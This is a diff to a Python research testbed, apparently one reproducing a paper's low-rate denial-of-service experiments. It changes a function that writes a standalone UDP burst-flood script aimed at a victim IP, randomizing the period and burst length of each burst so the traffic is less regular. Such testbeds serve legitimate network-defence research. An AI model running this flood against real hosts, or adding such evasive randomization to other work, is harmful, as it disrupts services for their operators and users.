@@ -434,8 +434,9 @@ class PlutoMonitor(threading.Thread):
 def write_attack_script(path: str):
     """
     Write a standalone Python script that generates LDoS traffic.
-    Parameters match Section II-A / Table IX:
-      T = 1 s,  L = 212 ms,  R = fill bottleneck,  72 flows (src ports).
+    Parameters match Section II-A / Table IX but randomized dynamically:
+      T = random between 0.5s and 2.5s
+      L = random between 0.05s and 0.5s
     """
     code = textwrap.dedent(f"""\
         #!/usr/bin/env python3
@@ -443,22 +444,24 @@ def write_attack_script(path: str):
         import socket, time, random, sys
 
         TARGET  = "{VICTIM_IP}"
-        T       = {ATTACK_PERIOD_S}          # attack period  (s)
-        L       = {BURST_DURATION_S}         # burst duration (s)
         N_FLOWS = {ATTACK_FLOW_COUNT}        # number of flows
         PKT_SZ  = 1400                       # bytes per packet
         PORTS   = list(range(9000, 9000 + N_FLOWS))
 
         sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-        print(f"[ATTACKER] LDoS: T={{T}}s  L={{L}}s  flows={{N_FLOWS}} → {{TARGET}}")
+        print(f"[ATTACKER] LDoS: Generating RANDOMIZED bursts → {{TARGET}}")
         sys.stdout.flush()
         burst_n = 0
 
         try:
             while True:
+                # Randomize T and L for this specific burst
+                t_val = round(random.uniform(0.5, 2.5), 2)
+                l_val = round(random.uniform(0.05, 0.5), 2)
+                
                 t0 = time.time()
                 cnt = 0
-                while time.time() - t0 < L:
+                while time.time() - t0 < l_val:
                     try:
                         sock.sendto(b"\\\\x00" * PKT_SZ,
                                     (TARGET, random.choice(PORTS)))
@@ -467,9 +470,9 @@ def write_attack_script(path: str):
                         pass
                 burst_n += 1
                 dur = time.time() - t0
-                print(f"[ATTACKER] Burst #{{burst_n}}: {{cnt}} pkts in {{dur:.3f}}s")
+                print(f"[ATTACKER] Burst #{{burst_n}}: {{cnt}} pkts in {{dur:.3f}}s (T={{t_val}}s, L={{l_val}}s)")
                 sys.stdout.flush()
-                gap = T - dur
+                gap = t_val - dur
                 if gap > 0:
                     time.sleep(gap)
         except KeyboardInterrupt:
